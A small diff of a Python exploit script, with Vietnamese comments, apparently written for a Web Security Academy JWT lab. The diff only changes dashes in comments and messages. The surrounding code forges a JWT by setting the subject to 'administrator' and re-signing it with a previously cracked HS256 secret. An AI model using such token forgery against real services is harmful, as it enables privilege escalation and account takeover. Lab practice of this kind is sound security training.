@@ -116,7 +116,7 @@ def main():
     parser.add_argument("-t", "--target", required=True, help="Target URL (e.g. https://xxx.web-security-academy.net)")
     parser.add_argument("-u", "--username", required=True, help="Valid username (wiener)")
     parser.add_argument("-p", "--password", required=True, help="Valid password (peter)")
-    parser.add_argument("-s", "--secret", required=True, help="JWT secret key (vd: secret1) — đã crack sẵn")
+    parser.add_argument("-s", "--secret", required=True, help="JWT secret key (vd: secret1) - đã crack sẵn")
     parser.add_argument("--proxy", default=None, help="Proxy URL (e.g. http://127.0.0.1:8080)")
     args = parser.parse_args()
 
@@ -148,11 +148,11 @@ def main():
     forged_payload = dict(payload)
     forged_payload["sub"] = "administrator"
 
-    # Giữ nguyên header gốc (alg=HS256, kid...) — quan trọng vì server dùng đúng key
+    # Giữ nguyên header gốc (alg=HS256, kid...) - quan trọng vì server dùng đúng key
     forged_token = exploit_bot.sign_hs256(header, forged_payload)
 
     if not exploit_bot.verify_hs256(forged_token):
-        print("[-] Tự verify thất bại — secret có thể sai.")
+        print("[-] Tự verify thất bại - secret có thể sai.")
         return
     print(f"[+] Token đã ký & verify OK: {forged_token[:80]}...")
 
